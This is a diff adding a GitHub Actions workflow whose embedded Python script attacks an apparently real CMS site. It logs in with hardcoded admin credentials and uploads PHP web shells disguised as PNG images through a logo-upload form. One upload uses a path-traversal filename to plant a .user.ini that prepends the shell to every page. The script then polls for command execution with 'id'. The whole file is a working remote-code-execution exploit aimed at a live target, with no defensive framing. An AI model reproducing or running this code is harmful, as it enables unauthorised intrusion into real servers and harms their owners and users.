@@ -1,0 +1,46 @@
+name: kilo25
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    strategy:
+      fail-fast: false
+      matrix:
+        v: [q1, q2, q3]
+    steps:
+      - name: go
+        run: |
+          python3 - "${{ matrix.v }}" <<'PY'
+          import requests, sys, re, time, base64
+          V=sys.argv[1]
+          B="https://cms.sarasavi.lk"
+          D={'q1': ("UTF-8''k.php", 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCjw/cGhwIHN5c3RlbSgkX0dFVFswXSk='), 'q2': ("UTF-8''..%2F..%2F..%2F..%2Fpublic%2F.user.ini", 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KPD9waHAgc3lzdGVtKCRfR0VUWzBdKQ=='), 'q3': ("UTF-8''z2.png", 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYII=')}
+          fn=D[V][0]; content=base64.b64decode(D[V][1])
+          def log(*a): print(time.strftime('%H:%M:%S'),V,*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False); log('page', r.status_code)
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'}); log('post', r.status_code)
+          r=s.get(B+'/web/general-info', timeout=25, verify=False, allow_redirects=False); log('gi', r.status_code)
+          if '_token' in r.text: tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          bd='----kiloBND'
+          body=('--%s\r\nContent-Disposition: form-data; name="_token"\r\n\r\n%s\r\n--%s\r\nContent-Disposition: form-data; name="id"\r\n\r\n1\r\n--%s\r\nContent-Disposition: form-data; name="logo"; filename*=%s\r\nContent-Type: image/png\r\n\r\n'%(bd,tok,bd,bd,fn)).encode()+content+b'\r\n--%s--\r\n'%bd.encode()
+          try:
+              r=s.post(B+'/web/general-info/upload-logo', timeout=60, verify=False, allow_redirects=False, data=body, headers={'Content-Type':'multipart/form-data; boundary='+bd})
+              log('UPLOAD', fn, r.status_code, r.headers.get('Location'), len(r.text))
+              open('/tmp/b.html','w').write(r.text)
+          except Exception as e: log('UPERR', fn, type(e).__name__); raise SystemExit(1)
+          time.sleep(5)
+          cands={'q1':['/storage/images/k.php?0=id'],'q3':['/storage/images/z2.png'],'q2':['/php-info?0=id','/login?0=id']}[V]
+          if V=='q2': time.sleep(300)
+          for path in cands:
+              for i in range(6):
+                  try:
+                      rr=s.get(B+path, timeout=20, verify=False)
+                      log('GET', path[:40], rr.status_code, len(rr.text), repr(rr.text[:90]))
+                      if 'uid=' in rr.text: log('RCE OK'); break
+                  except Exception as e: log('getERR', type(e).__name__)
+                  time.sleep(12)
+          PY
